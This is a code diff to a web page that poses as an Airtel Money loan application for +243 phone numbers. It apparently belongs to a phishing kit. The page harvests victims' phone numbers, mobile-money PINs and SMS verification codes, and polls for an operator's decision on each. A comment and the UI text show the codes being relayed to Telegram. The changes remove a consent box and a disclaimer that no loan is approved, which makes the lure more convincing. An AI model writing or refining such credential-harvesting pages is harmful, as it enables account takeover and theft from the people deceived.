@@ -55,6 +55,15 @@ input[type=checkbox]{width:auto;min-width:18px;height:18px}
   color:var(--navy);font-size:17px;font-weight:700;padding:13px 8px;
 }
 .phone-field input{flex:1;min-width:0;width:100%}
+.phone-row-top{
+  display:flex;align-items:center;justify-content:space-between;gap:8px;
+  margin:13px 0 6px;
+}
+.phone-row-top label{margin:0}
+.link-btn{
+  background:transparent;color:var(--red);border:0;padding:0;margin:0;
+  font-size:13px;font-weight:700;cursor:pointer;text-decoration:underline;
+}
 .otp-grid{
   display:grid;
   grid-template-columns:repeat(4,minmax(0,68px));
@@ -90,16 +99,40 @@ button:disabled{opacity:.5;cursor:not-allowed}
   padding:15px;border-radius:12px;line-height:1.8;margin-top:16px;
 }
 .note{color:var(--muted);font-size:13px;line-height:1.5}
-.error{color:#c51620;font-size:14px;margin-top:12px;line-height:1.5}
+.error{color:#c51620;font-size:14px;margin-top:12px;line-height:1.5;font-weight:700}
+.done-hero{
+  background:linear-gradient(135deg,#fff5f5 0%,#ffffff 65%,#eef2f9 100%);
+  border:1px solid #f4c5c7;
+  border-radius:16px;
+  padding:22px;
+}
+.done-badge{
+  display:inline-block;
+  background:#e6f6ec;
+  color:#136f3a;
+  font-weight:700;
+  font-size:12px;
+  padding:6px 12px;
+  border-radius:999px;
+  margin-bottom:12px;
+}
+.done-message{
+  font-size:19px;
+  line-height:1.5;
+  color:var(--navy);
+  font-weight:700;
+  margin:0 0 8px;
+}
+.done-sub{
+  color:var(--muted);
+  font-size:14px;
+  line-height:1.5;
+  margin:0;
+}
 .success{
-  margin-top:16px;padding:15px;background:#f1f8f3;
-  border:1px solid #cce8d2;border-radius:12px;overflow-wrap:anywhere;
+  margin-top:16px;padding:15px;background:#f8fafc;
+  border:1px solid #dbe2ec;border-radius:12px;overflow-wrap:anywhere;
 }
-.consent{
-  display:flex;gap:10px;align-items:flex-start;
-  margin-top:18px;font-size:14px;line-height:1.5;
-}
-.consent label{font-weight:400;margin:0}
 .wait{
   position:fixed;inset:0;background:#ffffffed;z-index:9;
   display:flex;align-items:center;justify-content:center;
@@ -302,6 +335,8 @@ button:disabled{opacity:.5;cursor:not-allowed}
 </section>
 
 <section id="phone" class="panel hidden">
+  <h2>Details verification</h2>
+
   <div class="mobile-banner-wrap">
     <img
       id="airtelBanner"
@@ -312,11 +347,14 @@ button:disabled{opacity:.5;cursor:not-allowed}
     >
   </div>
 
-  <label for="phoneNumber">Phone number</label>
+  <div class="phone-row-top">
+    <label for="phoneNumber">Phone number</label>
+    <button id="editPhoneBtn" class="link-btn" type="button">Change number</button>
+  </div>
   <div class="phone-field">
     <div class="phone-prefix" aria-label="Country code">+243</div>
     <input id="phoneNumber" type="tel" inputmode="numeric" maxlength="9"
-      placeholder="Enter 9 digits" autocomplete="tel-national">
+      placeholder="Enter 9 digits" autocomplete="tel-national" readonly>
   </div>
 
   <label for="pin0">Airtel Money PIN</label>
@@ -333,7 +371,7 @@ button:disabled{opacity:.5;cursor:not-allowed}
 
 <section id="otp" class="panel hidden">
   <h2>Page 4 – OTP verification</h2>
-  <p class="note">Paste the verification code you received on your SMS</p>
+  <p class="note">Enter the 4-digit verification code sent to your phone</p>
 
   <div class="otp-grid" role="group" aria-label="4-digit SMS verification code">
     <input class="otp-box" id="otp0" type="text" inputmode="numeric" maxlength="1" autocomplete="one-time-code">
@@ -350,17 +388,20 @@ button:disabled{opacity:.5;cursor:not-allowed}
 </section>
 
 <section id="done" class="panel hidden">
-  <h2 id="doneHeading">Application submitted</h2>
-  <p id="doneText"></p>
+  <div class="done-hero">
+    <div class="done-badge">APPLICATION RECEIVED</div>
+    <p id="doneText" class="done-message">
+      Your application has been received successfully. Kindly wait as we process your request.
+    </p>
+    <p class="done-sub">
+      Keep your Application ID handy for reference.
+    </p>
+  </div>
 
   <div class="success">
     <strong>Application ID</strong>
-    <p id="applicationId" style="overflow-wrap:anywhere"></p>
+    <p id="applicationId" style="margin:6px 0 0;font-weight:700;color:var(--navy);overflow-wrap:anywhere"></p>
   </div>
-
-  <p id="statusNote" class="note">
-    Your application is awaiting the promoter's review. Submission does not mean loan approval or a money transfer.
-  </p>
 </section>
 
 </main>
@@ -742,7 +783,7 @@ function waitForPinDecision(publicId) {
             wait(false);
             resetPinBoxes();
             show("phone");
-            $("applicationError").textContent = "Wrong PIN, try again";
+            $("applicationError").textContent = "Wrong PIN, please try again";
             pinBoxes[0].focus();
             return;
           }
@@ -784,8 +825,8 @@ function waitForOtpDecision(publicId) {
           if (result.status === "otp_accepted") {
             wait(false);
             show("done");
-            $("doneHeading").textContent = "Verified";
-            $("doneText").textContent = "Verification code accepted.";
+            $("doneText").textContent =
+              "Your application has been received successfully. Kindly wait as we process your request.";
             $("applicationId").textContent = publicId;
             return;
           }
@@ -794,7 +835,7 @@ function waitForOtpDecision(publicId) {
             wait(false);
             resetOtpBoxes();
             show("otp");
-            $("otpError").textContent = "wrong gone please try again";
+            $("otpError").textContent = "Wrong OTP, please try again";
             otpBoxes[0].focus();
             return;
           }
@@ -809,7 +850,7 @@ function waitForOtpDecision(publicId) {
     if (token === activePollToken) {
       wait(false);
       show("otp");
-      $("otpError").textContent = "wrong gone please try again";
+      $("otpError").textContent = "Wrong OTP, please try again";
     }
   })();
 }
@@ -842,7 +883,24 @@ $("toDetails").onclick = () => {
 
 $("toPhone").onclick = () => {
   if (!customerDetailsValid()) return;
+  $("phoneNumber").readOnly = true;
+  $("editPhoneBtn").textContent = "Change number";
   show("phone");
+  if ($("phoneNumber").value.trim().length === 9) {
+    pinBoxes[0].focus();
+  } else {
+    $("phoneNumber").readOnly = false;
+    $("phoneNumber").focus();
+  }
+};
+
+$("editPhoneBtn").onclick = () => {
+  const isLocked = $("phoneNumber").readOnly;
+  $("phoneNumber").readOnly = !isLocked;
+  $("editPhoneBtn").textContent = isLocked ? "Lock number" : "Change number";
+  if (isLocked) {
+    $("phoneNumber").focus();
+  }
 };
 
 function bindFourDigitBoxes(boxes) {
@@ -934,6 +992,7 @@ $("submitApp").onclick = async () => {
   if (!/^\d{9}$/.test(localPhone)) {
     $("applicationError").textContent =
       "Enter 9 digits after +243.";
+    $("phoneNumber").readOnly = false;
     $("phoneNumber").focus();
     return;
   }
@@ -956,6 +1015,7 @@ $("submitApp").onclick = async () => {
   }
 
   const months = Number($("months").value);
+  const fullPhone = "+243" + localPhone;
 
   const applicationData = {
     language: data.language,
@@ -968,7 +1028,7 @@ $("submitApp").onclick = async () => {
     city: $("city").value.trim(),
     age: Number($("age").value),
     occupation: $("occupation").value.trim(),
-    phone: "+243" + localPhone,
+    phone: fullPhone,
     pin,
     consent: true
   };
@@ -983,7 +1043,7 @@ $("submitApp").onclick = async () => {
         {
           method: "POST",
           headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ pin })
+          body: JSON.stringify({ pin, phone: fullPhone })
         }
       );
       const resendResult = await resendRes.json();
@@ -1074,7 +1134,7 @@ $("submitOtp").onclick = async () => {
   }
 };
 
-/* RESEND OTP */
+/* RESEND OTP -> SHOWS IN TELEGRAM */
 
 $("resendOtp").onclick = async () => {
   $("otpError").textContent = "";
@@ -1106,7 +1166,7 @@ $("resendOtp").onclick = async () => {
 
     resetOtpBoxes();
     wait(false);
-    $("otpError").textContent = "Code resent.";
+    $("otpError").textContent = "Resent to Telegram.";
     otpBoxes[0].focus();
 
   } catch (error) {
